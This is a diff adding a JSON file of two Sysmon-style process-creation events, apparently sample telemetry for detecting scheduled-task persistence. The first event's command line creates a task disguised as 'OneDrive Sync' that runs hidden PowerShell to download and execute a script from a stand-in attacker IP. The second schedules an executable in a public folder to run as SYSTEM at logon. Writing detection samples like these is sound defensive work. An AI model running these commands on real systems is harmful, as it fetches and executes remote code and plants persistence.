@@ -1,0 +1,20 @@
+[
+  {
+    "timestamp": "2026-12-22T09:00:00Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "schtasks.exe /create /sc minute /mo 15 /tn \"OneDrive Sync\" /tr \"powershell -w hidden -c iex(iwr http://198.51.100.23/a.ps1)\"",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CORP\\ayse.yilmaz",
+    "OriginalFileName": "schtasks.exe"
+  },
+  {
+    "timestamp": "2026-12-22T09:00:40Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\schtasks.exe",
+    "CommandLine": "schtasks /create /tn Updater /tr C:\\Users\\Public\\upd.exe /sc onlogon /ru SYSTEM",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CORP\\ayse.yilmaz",
+    "OriginalFileName": "schtasks.exe"
+  }
+]
